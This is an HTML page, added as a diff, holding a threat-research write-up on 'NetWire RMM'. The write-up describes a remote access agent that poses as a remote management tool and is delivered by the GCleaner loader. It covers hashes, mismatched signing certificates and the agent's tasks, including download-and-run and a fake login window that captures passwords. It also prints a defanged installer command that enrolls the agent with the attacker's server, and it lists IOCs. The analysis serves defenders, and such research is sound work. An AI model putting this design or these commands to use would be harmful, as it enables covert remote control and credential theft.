@@ -1,0 +1,628 @@
+<!DOCTYPE html>
+<html lang="en"><head>
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="twitter:card" content="summary_large_image" /><!-- Begin Jekyll SEO tag v2.9.1 -->
+<title>NetWire RMM | OALABS Research</title>
+<meta name="generator" content="Jekyll v4.1.1" />
+<meta property="og:title" content="NetWire RMM" />
+<meta property="og:locale" content="en_US" />
+<meta name="description" content="A remote access agent that poses as a remote management product" />
+<meta name="twitter:description" property="og:description" content="A remote access agent that poses as a remote management product" />
+<link rel="canonical" href="https://research.openanalysis.net/netwire-rmm/rat/rmm/gcleaner/2026/12/30/netwire-rmm.html" />
+<meta property="og:url" content="https://research.openanalysis.net/netwire-rmm/rat/rmm/gcleaner/2026/12/30/netwire-rmm.html" />
+<meta property="og:site_name" content="OALABS Research" />
+<meta property="og:type" content="article" />
+<meta property="article:published_time" content="2026-12-30T00:00:00+00:00" />
+<meta property="article:modified_time" content="2026-12-30T00:00:00+00:00" />
+<meta name="twitter:card" content="summary" />
+<meta name="twitter:title" content="NetWire RMM" />
+<script type="application/ld+json">
+{"@context":"https://schema.org","@type":"BlogPosting","dateModified":"2026-12-30T00:00:00+00:00","datePublished":"2026-12-30T00:00:00+00:00","description":"A remote access agent that poses as a remote management product","headline":"NetWire RMM","mainEntityOfPage":{"@type":"WebPage","@id":"https://research.openanalysis.net/netwire-rmm/rat/rmm/gcleaner/2026/12/30/netwire-rmm.html"},"url":"https://research.openanalysis.net/netwire-rmm/rat/rmm/gcleaner/2026/12/30/netwire-rmm.html"}</script>
+<!-- End Jekyll SEO tag -->
+<link rel="stylesheet" href="/assets/css/style.css"><link type="application/atom+xml" rel="alternate" href="https://research.openanalysis.net/feed.xml" title="OALABS Research" /><link rel="shortcut icon" type="image/x-icon" href="/images/favicon.ico"><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/Primer/15.2.0/primer.css" integrity="sha512-xTz2ys4coGAOz8vuV1NcQBkgVmKhsSEtjbqyMJbBHRplFuvKIUo6xhLHpAyPt9mfR6twHJgn9OgVLuqOvjeBhg==" crossorigin="anonymous" />
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.14.0/css/all.min.css" integrity="sha512-1PKOgIY59xJ8Co8+NE6FZ+LOAZKjy+KY8iq0G4B3CyeY6wYHN3yt9PW0XpSriVlkMXe40PTKnXrLnZ9+fkDaog==" crossorigin="anonymous" />
+
+<script>
+function wrap_img(fn) {
+    if (document.attachEvent ? document.readyState === "complete" : document.readyState !== "loading") {
+        var elements = document.querySelectorAll(".post img");
+        Array.prototype.forEach.call(elements, function(el, i) {
+            if (el.getAttribute("title") && (el.className != "emoji")) {
+                const caption = document.createElement('figcaption');
+                var node = document.createTextNode(el.getAttribute("title"));
+                caption.appendChild(node);
+                const wrapper = document.createElement('figure');
+                wrapper.className = 'image';
+                el.parentNode.insertBefore(wrapper, el);
+                el.parentNode.removeChild(el);
+                wrapper.appendChild(el);
+                wrapper.appendChild(caption);
+            }
+        });
+    } else { document.addEventListener('DOMContentLoaded', fn); }
+}
+window.onload = wrap_img;
+</script>
+
+<script>
+    document.addEventListener("DOMContentLoaded", function(){
+    // add link icon to anchor tags
+    var elem = document.querySelectorAll(".anchor-link")
+    elem.forEach(e => (e.innerHTML = '<i class="fas fa-link fa-xs"></i>'));
+    });
+</script>
+</head>
+<body><header class="site-header">
+
+  <div class="wrapper"><a class="site-title" rel="author" href="/">OALABS Research</a><nav class="site-nav">
+        <input type="checkbox" id="nav-trigger" class="nav-trigger" />
+        <label for="nav-trigger">
+          <span class="menu-icon">
+            <svg viewBox="0 0 18 15" width="18px" height="15px">
+              <path d="M18,1.484c0,0.82-0.665,1.484-1.484,1.484H1.484C0.665,2.969,0,2.304,0,1.484l0,0C0,0.665,0.665,0,1.484,0 h15.032C17.335,0,18,0.665,18,1.484L18,1.484z M18,7.516C18,8.335,17.335,9,16.516,9H1.484C0.665,9,0,8.335,0,7.516l0,0 c0-0.82,0.665-1.484,1.484-1.484h15.032C17.335,6.031,18,6.696,18,7.516L18,7.516z M18,13.516C18,14.335,17.335,15,16.516,15H1.484 C0.665,15,0,14.335,0,13.516l0,0c0-0.82,0.665-1.483,1.484-1.483h15.032C17.335,12.031,18,12.695,18,13.516L18,13.516z"/>
+            </svg>
+          </span>
+        </label>
+
+        <div class="trigger"><a class="page-link" href="/categories/">Tags</a></div>
+      </nav></div>
+</header>
+<main class="page-content" aria-label="Content">
+      <div class="wrapper">
+        <article class="post h-entry" itemscope itemtype="http://schema.org/BlogPosting">
+
+  <header class="post-header">
+    <h1 class="post-title p-name" itemprop="name headline">NetWire RMM</h1><p class="page-description">A remote access agent that poses as a remote management product</p><p class="post-meta post-meta-title"><time class="dt-published" datetime="2026-12-30T00:00:00+00:00" itemprop="datePublished">
+        Dec 30, 2026
+      </time>
+       • <span class="read-time" title="Estimated read time">
+    
+    
+      6 min read
+    
+</span></p>
+
+    
+      <p class="category-tags"><i class="fas fa-tags category-tags-icon"></i></i> 
+      
+        <a class="category-tags-link" href="/categories/#netwire-rmm">netwire-rmm</a>
+        &nbsp;
+      
+        <a class="category-tags-link" href="/categories/#rat">rat</a>
+        &nbsp;
+      
+        <a class="category-tags-link" href="/categories/#rmm">rmm</a>
+        &nbsp;
+      
+        <a class="category-tags-link" href="/categories/#gcleaner">gcleaner</a>
+        
+      
+      </p>
+    
+
+    
+      
+        <div class="pb-5 d-flex flex-justify-left">
+            <div class="px-2">
+                <a href="https://www.youtube.com/c/OALabs" role="button" target="_blank">
+                    <img class="notebook-badge-image" src="https://img.shields.io/badge/-YouTube-FF0000" alt="Join us on YouTube">
+                </a>
+            </div>
+            <div class="px-2">
+                <a href="https://www.twitch.tv/oalabslive" role="button" target="_blank">
+                    <img class="notebook-badge-image" src="https://img.shields.io/twitch/status/oalabslive?style=social" alt="Join us on Twitch">
+                </a>
+            </div>
+            <div class="px-2">
+                <a href="https://discord.gg/cw4U3WHvpn" role="button" target="_blank">
+                    <img class="notebook-badge-image" src="https://img.shields.io/badge/-Join Our Discord-blueviolet" alt="Join Discord">
+                </a>
+            </div>
+            <div class="px-2">
+                <a href="https://www.patreon.com/oalabs" role="button" target="_blank">
+                    <img class="notebook-badge-image" src="https://img.shields.io/badge/-OALABS Patreon-FF424D" alt="Support us on Patreon">
+                </a>
+            </div>
+          <div class="px-2">
+
+    <a href="https://github.com/OALabs/research/tree/master/_notebooks/2026-12-30-netwire-rmm.ipynb" role="button" target="_blank">
+<img class="notebook-badge-image" src="/assets/badges/github.svg" alt="View On GitHub">
+    </a>
+</div>
+
+          
+          
+          
+        </div>
+      </header>
+
+  <div class="post-content e-content" itemprop="articleBody">
+    <ul id="toc" class="section-nav">
+<li class="toc-entry toc-h2"><a href="#Overview">Overview </a>
+<ul>
+<li class="toc-entry toc-h3"><a href="#Name">Name </a></li>
+<li class="toc-entry toc-h3"><a href="#Website">Website </a></li>
+<li class="toc-entry toc-h3"><a href="#Is-it-a-real-product?">Is it a real product? </a></li>
+</ul>
+</li>
+<li class="toc-entry toc-h2"><a href="#Samples">Samples </a>
+<ul>
+<li class="toc-entry toc-h3"><a href="#Certificates">Certificates </a></li>
+</ul>
+</li>
+<li class="toc-entry toc-h2"><a href="#Analysis">Analysis </a>
+<ul>
+<li class="toc-entry toc-h3"><a href="#Installer">Installer </a></li>
+<li class="toc-entry toc-h3"><a href="#Agent">Agent </a></li>
+<li class="toc-entry toc-h3"><a href="#Network">Network </a></li>
+<li class="toc-entry toc-h3"><a href="#Service-host">Service host </a></li>
+</ul>
+</li>
+<li class="toc-entry toc-h2"><a href="#IOCs">IOCs </a>
+<ul>
+<li class="toc-entry toc-h3"><a href="#Network">Network </a></li>
+<li class="toc-entry toc-h3"><a href="#Host">Host </a></li>
+<li class="toc-entry toc-h3"><a href="#Certificates">Certificates </a></li>
+</ul>
+</li>
+</ul><!--
+#################################################
+### THIS FILE WAS AUTOGENERATED! DO NOT EDIT! ###
+#################################################
+# file to edit: _notebooks/2026-12-30-netwire-rmm.ipynb
+-->
+
+<div class="container" id="notebook-container">
+        
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="Overview">
+<a class="anchor" href="#Overview" aria-hidden="true"><span class="octicon octicon-link"></span></a>Overview<a class="anchor-link" href="#Overview"> </a>
+</h2>
+<p>NetWire RMM is a remote access agent written in Node.js. It looks like a commercial remote monitoring and management (RMM) product, but we found no vendor, no product documentation and no public reporting on it as of 2026-12-30. It was delivered by the malware loader GCleaner.</p>
+<h3 id="Name">
+<a class="anchor" href="#Name" aria-hidden="true"><span class="octicon octicon-link"></span></a>Name<a class="anchor-link" href="#Name"> </a>
+</h3>
+<p>The name is the developer's. It is used in the certificate that signs the files. We found no connection to the NetWire RAT (NetWiredRC), whose suspected operator was arrested in 2023. That one is native code. This one is JavaScript with a small .NET helper.</p>
+<h3 id="Website">
+<a class="anchor" href="#Website" aria-hidden="true"><span class="octicon octicon-link"></span></a>Website<a class="anchor-link" href="#Website"> </a>
+</h3>
+<p>The website shows a login page for an "Admin Control Center". It describes NetWire RMM as "a single self-hosted console built for managed service teams". It has no company name, price or sign-up. Accounts are "provisioned by a platform administrator".</p>
+<p><img src="https://i.imgur.com/PnkC9H8.png" alt=""></p>
+<h3 id="Is-it-a-real-product?">
+<a class="anchor" href="#Is-it-a-real-product?" aria-hidden="true"><span class="octicon octicon-link"></span></a>Is it a real product?<a class="anchor-link" href="#Is-it-a-real-product?"> </a>
+</h3>
+<p>It is not known who is behind it or how it is offered. These facts speak against a normal RMM product:</p>
+<ul>
+<li>Two builds were delivered by GCleaner, which installs malware for paying customers.</li>
+<li>One of these builds is named <code>svchost</code>, after the Windows system process.</li>
+<li>The domain <code>netwireremote[.]com</code> was registered on 2026-12-10.</li>
+<li>The certificate "NetWire RMM" is self-signed. It was created on 2026-12-11.</li>
+<li>The two certificates from public certificate authorities are in names that do not match the product. One of them is revoked.</li>
+<li>The installer runs without a window. Version 1.6 also hides the program folder and sets <code>SystemComponent</code>, so that the program is not in the list of installed apps.</li>
+<li>In version 1.6, the installer is deleted after the installation if it is in the Downloads folder.</li>
+<li>The agent does not ask the user before a remote session starts.</li>
+</ul>
+
+</div>
+</div>
+</div>
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="Samples">
+<a class="anchor" href="#Samples" aria-hidden="true"><span class="octicon octicon-link"></span></a>Samples<a class="anchor-link" href="#Samples"> </a>
+</h2>
+<table>
+<thead>
+<tr>
+<th>SHA256</th>
+<th>Component</th>
+<th>Version</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>b91a84e3fd12cad45973cf90a58175c9350c1bee486173226d23e2297b1489f2</code></td>
+<td>Installer, Certum certificate</td>
+<td>1.6.1</td>
+</tr>
+<tr>
+<td><code>6147a2dc298ef944fe4df74775657588f16c42cd37baf73eac862e42349fb171</code></td>
+<td>Installer, self-signed</td>
+<td>1.6.1</td>
+</tr>
+<tr>
+<td><code>142e0e3745debda81dedfe9800b295f5131f27a8daa84e09158d2f26597bc56c</code></td>
+<td>Agent, <code>netwire.exe</code>
+</td>
+<td>1.6.1</td>
+</tr>
+<tr>
+<td><code>db118ce3feac143f88107ce59461cfbb5b479b03f9e34b16c5aa3f3032380cd6</code></td>
+<td>Service host</td>
+<td>1.6.1</td>
+</tr>
+<tr>
+<td><code>217bc4271085d53722def43880542ea1e05ebc937b27bc4a6e421af7fd9b0390</code></td>
+<td>Installer, self-signed</td>
+<td>1.6.0</td>
+</tr>
+<tr>
+<td><code>577d0758a9f06c8ac63f71d15821842e3de1cf340ff5276cb91abf73bc91b755</code></td>
+<td>Agent, <code>svchost.exe</code>
+</td>
+<td>1.6.0</td>
+</tr>
+<tr>
+<td><code>6c46e2a90852658e50ee515f60849eefa077884a58414e93c0511f082d263a28</code></td>
+<td>Service host</td>
+<td>1.6.0</td>
+</tr>
+<tr>
+<td><code>ce2248a19f4b2eb3094d76837319f59d909e633baa2c09e02cb5bb7e36bd5601</code></td>
+<td>Installer, SSL.com certificate</td>
+<td>1.3.1</td>
+</tr>
+<tr>
+<td><code>056c2b3c7435df281d7722035e646f781f3f8108673c124729887a8893a38795</code></td>
+<td>Agent, <code>netwire-agent.exe</code>
+</td>
+<td>1.3.1</td>
+</tr>
+<tr>
+<td><code>12bbb4bd65504d65291af334234b14b92ecad185471a111bedbf11205564267c</code></td>
+<td>Service host</td>
+<td>1.3.1</td>
+</tr>
+</tbody>
+</table>
+<p>The product name is different in each version: "NetWire Agent" in 1.3.1, "svchost" in 1.6.0 and "NetWire" in 1.6.1. The two 1.6.1 installers are the same file with different signatures.</p>
+<p>Intelligence from our partners at the <a href="https://loaderinsight.agency/">Loader Insight Agency</a> (LIA) shows that GCleaner delivered <a href="https://loaderinsight.agency/?p=payload_view&amp;hash=217bc4271085d53722def43880542ea1e05ebc937b27bc4a6e421af7fd9b0390">version 1.6.0</a> and <a href="https://loaderinsight.agency/?p=payload_view&amp;hash=b91a84e3fd12cad45973cf90a58175c9350c1bee486173226d23e2297b1489f2">version 1.6.1</a> from the same URL on 2026-12-30.</p>
+<table>
+<thead>
+<tr>
+<th>Time (UTC)</th>
+<th>Event</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>2026-12-10 01:09</td>
+<td>Domain registered</td>
+</tr>
+<tr>
+<td>2026-12-11 08:18</td>
+<td>Start date of the self-signed certificate</td>
+</tr>
+<tr>
+<td>2026-12-12 07:15</td>
+<td>Version 1.3.1 signed with an SSL.com certificate</td>
+</tr>
+<tr>
+<td>2026-12-29 17:13</td>
+<td>Version 1.6.0 signed with the self-signed certificate</td>
+</tr>
+<tr>
+<td>2026-12-30 10:30</td>
+<td>Version 1.6.0 delivered by GCleaner</td>
+</tr>
+<tr>
+<td>2026-12-30 13:09</td>
+<td>Version 1.6.1 signed with the self-signed certificate</td>
+</tr>
+<tr>
+<td>2026-12-30 13:21</td>
+<td>Version 1.6.1 signed with a Certum certificate</td>
+</tr>
+<tr>
+<td>2026-12-30 13:23</td>
+<td>Version 1.6.1 delivered by GCleaner</td>
+</tr>
+</tbody>
+</table>
+<h3 id="Certificates">
+<a class="anchor" href="#Certificates" aria-hidden="true"><span class="octicon octicon-link"></span></a>Certificates<a class="anchor-link" href="#Certificates"> </a>
+</h3>
+<p>The signatures are valid for the files: the signed hashes match, and no certificate was copied from another program. The problem is the name on them.</p>
+<table>
+<thead>
+<tr>
+<th>Certificate</th>
+<th>Issued by</th>
+<th>Name on the certificate</th>
+<th>Result</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Self-signed</td>
+<td>Itself</td>
+<td>"NetWire RMM"</td>
+<td>
+<strong>Fake.</strong> No certificate authority checked the name, and Windows does not trust it</td>
+</tr>
+<tr>
+<td>SSL.com</td>
+<td>SSL.com, a public certificate authority</td>
+<td>"LAST OG TANK AS", Rud, Norway</td>
+<td>
+<strong>Mismatched and revoked.</strong> The files say "NetWire RMM" or "Calculator"</td>
+</tr>
+<tr>
+<td>Certum</td>
+<td>Certum, a public certificate authority</td>
+<td>"Leslie Emmett", Acworth, Georgia, US</td>
+<td>
+<strong>Mismatched.</strong> The files say "NetWire" or "Calculator". Not revoked as of 2026-12-30</td>
+</tr>
+</tbody>
+</table>
+<p>The revocation of the SSL.com certificate is dated 2026-11-20, before its first day of use, so none of its signatures are valid any more.</p>
+<p>Only the certificates connect LAST OG TANK AS and Leslie Emmett to the developer. Their names may have been used without their knowledge. The signing times are from the timestamps in the signatures.</p>
+<p>The SSL.com and Certum certificates lead to the same party or the same signing service. Both were also used on a .NET launcher named <code>Calculator</code>. One copy was signed with the SSL.com certificate on 2026-12-08 and one with the Certum certificate on 2026-12-28. Another copy with the SSL.com certificate was uploaded to UnpacMe on 2026-12-04. GCleaner delivered the Certum copy on 2026-12-28 from the same URL as NetWire RMM. The launcher only starts <code>Calculator.dll</code>, a separate file, so its purpose is not known.</p>
+<table>
+<thead>
+<tr>
+<th>SHA256</th>
+<th>Certificate</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>5a83b5f2dcc71065ee4bce1f19d101478b7bffb8af1e2d6c75555659c41b318c</code></td>
+<td>SSL.com</td>
+</tr>
+<tr>
+<td><code>3da78a78931ef342e840a61dc226f94ebfb5481d9937876cdd3948e42bb46d34</code></td>
+<td>SSL.com</td>
+</tr>
+<tr>
+<td><code>4fd1a486683c83cbbb8803064c3ff24d8767116003dcc6a1880b7ec8cc39cc7d</code></td>
+<td>Certum</td>
+</tr>
+</tbody>
+</table>
+<p>The SSL.com certificate is also on a calculator written in Go, <code>95ec55eae24b6712fbf52cdd3c803cec5d7b087947574eae218def50f535ffd2</code>. LIA saw GCleaner deliver it from the same URL on 2026-12-11.</p>
+
+</div>
+</div>
+</div>
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="Analysis">
+<a class="anchor" href="#Analysis" aria-hidden="true"><span class="octicon octicon-link"></span></a>Analysis<a class="anchor-link" href="#Analysis"> </a>
+</h2>
+<h3 id="Installer">
+<a class="anchor" href="#Installer" aria-hidden="true"><span class="octicon octicon-link"></span></a>Installer<a class="anchor-link" href="#Installer"> </a>
+</h3>
+<p>The installer is made with NSIS. In version 1.6.1, it writes the files to <code>C:\Program Files\NetWire</code> and then runs the agent once with the server and an enrollment token:</p>
+
+<pre><code>netwire.exe install --silent --package exe --verify --server "hxxps://rmm.netwireremote[.]com" --token "&lt;prefix&gt;.&lt;secret&gt;"</code></pre>
+<p>All builds use the same server. Each version has a different token, and the two 1.6.1 installers share one. The server and the token are not in the agent.</p>
+<p>The agent creates a service named <code>NetWireAgent</code> that runs as SYSTEM. Only SYSTEM and administrators can access the service or the data folder <code>C:\ProgramData\NetWire</code>.</p>
+<h3 id="Agent">
+<a class="anchor" href="#Agent" aria-hidden="true"><span class="octicon octicon-link"></span></a>Agent<a class="anchor-link" href="#Agent"> </a>
+</h3>
+<p>The agent is a Node.js program packed with <code>pkg</code>. Its JavaScript is minified but not encrypted. It also has code for Linux and macOS, but all known files are for Windows.</p>
+<p>These are the tasks in version 1.6.1:</p>
+<table>
+<thead>
+<tr>
+<th>Task</th>
+<th>Action</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>
+<code>command</code>, <code>script</code>, <code>tool</code>
+</td>
+<td>Run commands and scripts with cmd, PowerShell or Python</td>
+</tr>
+<tr>
+<td><code>blob</code></td>
+<td>Download a file and run it (EXE, MSI, PowerShell or cmd)</td>
+</tr>
+<tr>
+<td><code>transfer</code></td>
+<td>Read and write files</td>
+</tr>
+<tr>
+<td><code>scan</code></td>
+<td>Send the installed software, services, updates and security settings</td>
+</tr>
+<tr>
+<td><code>clipboard</code></td>
+<td>Read or set the clipboard</td>
+</tr>
+<tr>
+<td><code>prompt</code></td>
+<td>Show a login window and send the typed username and password to the server</td>
+</tr>
+<tr>
+<td>
+<code>chat</code>, <code>message</code>
+</td>
+<td>Show a window with a message to the user</td>
+</tr>
+<tr>
+<td><code>privacy</code></td>
+<td>Cover all screens with a black window</td>
+</tr>
+<tr>
+<td><code>power</code></td>
+<td>Shut down, restart, lock or keep the machine awake</td>
+</tr>
+<tr>
+<td><code>patch</code></td>
+<td>Install Windows updates</td>
+</tr>
+<tr>
+<td><code>reconfigure</code></td>
+<td>Change the server</td>
+</tr>
+<tr>
+<td><code>uninstall</code></td>
+<td>Remove the agent</td>
+</tr>
+</tbody>
+</table>
+<p>The operator can also see the screen and control the mouse and keyboard. This is done with a PowerShell script, <code>remote-helper.ps1</code>.</p>
+<p>The title and the text of the login window are set by the operator, so it can pose as the login of any program. When the user submits it, the agent reports <code>captured for &lt;username&gt;</code>.</p>
+<h3 id="Network">
+<a class="anchor" href="#Network" aria-hidden="true"><span class="octicon octicon-link"></span></a>Network<a class="anchor-link" href="#Network"> </a>
+</h3>
+<p>The agent sends the token to <code>/api/agent/enroll</code> and gets an ID and a secret. It then keeps a WebSocket connection open to <code>/ws/agent</code> and also asks for tasks at <code>/api/agent/poll</code> every 6 seconds. HTTP requests have the user agent <code>NetwireAgent/1.0</code> and the headers <code>x-agent-id</code> and <code>x-agent-secret</code>.</p>
+<h3 id="Service-host">
+<a class="anchor" href="#Service-host" aria-hidden="true"><span class="octicon octicon-link"></span></a>Service host<a class="anchor-link" href="#Service-host"> </a>
+</h3>
+<p><code>NetWireAgentHost.exe</code> is a .NET program. It runs the agent as a Windows service, encrypts the agent's secret with DPAPI and deletes the installer.</p>
+
+</div>
+</div>
+</div>
+<div class="cell border-box-sizing text_cell rendered">
+<div class="inner_cell">
+<div class="text_cell_render border-box-sizing rendered_html">
+<h2 id="IOCs">
+<a class="anchor" href="#IOCs" aria-hidden="true"><span class="octicon octicon-link"></span></a>IOCs<a class="anchor-link" href="#IOCs"> </a>
+</h2>
+<h3 id="Network">
+<a class="anchor" href="#Network" aria-hidden="true"><span class="octicon octicon-link"></span></a>Network<a class="anchor-link" href="#Network"> </a>
+</h3>
+<table>
+<thead>
+<tr>
+<th>Indicator</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>rmm.netwireremote[.]com</code></td>
+<td>Server</td>
+</tr>
+<tr>
+<td><code>netwireremote[.]com</code></td>
+<td>Domain of the developer</td>
+</tr>
+<tr>
+<td><code>NetwireAgent/1.0</code></td>
+<td>User agent</td>
+</tr>
+<tr>
+<td><code>hxxp://109.238.86[.]13/service</code></td>
+<td>Installer download (GCleaner)</td>
+</tr>
+</tbody>
+</table>
+<h3 id="Host">
+<a class="anchor" href="#Host" aria-hidden="true"><span class="octicon octicon-link"></span></a>Host<a class="anchor-link" href="#Host"> </a>
+</h3>
+<table>
+<thead>
+<tr>
+<th>Indicator</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>C:\Program Files\NetWire\</code></td>
+<td>Program folder, hidden (1.6.1)</td>
+</tr>
+<tr>
+<td><code>C:\ProgramData\NetWire\</code></td>
+<td>Config and logs</td>
+</tr>
+<tr>
+<td><code>NetWireAgent</code></td>
+<td>Service</td>
+</tr>
+<tr>
+<td><code>NetWireAgent-&lt;10 hex characters&gt;</code></td>
+<td>Temporary scheduled tasks for actions in the user's session</td>
+</tr>
+<tr>
+<td><code>NetWireAgentUninstall</code></td>
+<td>Scheduled task for the removal</td>
+</tr>
+<tr>
+<td><code>HKLM\Software\Microsoft\Windows\CurrentVersion\Uninstall\NetWire</code></td>
+<td>Holds the server in <code>EnrollServer</code> (1.6)</td>
+</tr>
+</tbody>
+</table>
+<h3 id="Certificates">
+<a class="anchor" href="#Certificates" aria-hidden="true"><span class="octicon octicon-link"></span></a>Certificates<a class="anchor-link" href="#Certificates"> </a>
+</h3>
+<table>
+<thead>
+<tr>
+<th>SHA1 thumbprint</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>68c427b1f68546012f3d31d15edbe227e51c2a6e</code></td>
+<td>Self-signed (fake), "NetWire RMM"</td>
+</tr>
+<tr>
+<td><code>1f980e65b3ed4aa5b0c9ce794a20da974052c13a</code></td>
+<td>Certum, "Leslie Emmett", name does not match the program, serial <code>0b25ff284a7b2a69eefe78f914404ecc</code>
+</td>
+</tr>
+<tr>
+<td><code>7ec5f4c2d12af7de05f4402cce23af4b800b9e23</code></td>
+<td>SSL.com, "LAST OG TANK AS", name does not match the program, revoked, serial <code>547ef6ce687c02a90d0cb007b47bc642</code>
+</td>
+</tr>
+</tbody>
+</table>
+
+</div>
+</div>
+</div>
+</div>
+
+
+
+  </div><a class="u-url" href="/netwire-rmm/rat/rmm/gcleaner/2026/12/30/netwire-rmm.html" hidden></a>
+</article>
+
+      </div>
+    </main><footer class="site-footer h-card">
+  <data class="u-url" href="/"></data>
+
+  <div class="wrapper">
+
+    <div class="footer-col-wrapper">
+      <div class="footer-col">
+        <p class="feed-subscribe">
+          <a href="/feed.xml">
+            <svg class="svg-icon orange">
+              <use xlink:href="/assets/minima-social-icons.svg#rss"></use>
+            </svg><span>Subscribe</span>
+          </a>
+        </p>
+      </div>
+      <div class="footer-col">
+        <p></p>
+      </div>
+    </div>
+
+    <div class="social-links"><ul class="social-media-list"></ul>
+</div>
+
+  </div>
+
+</footer>
+</body>
+
+</html>
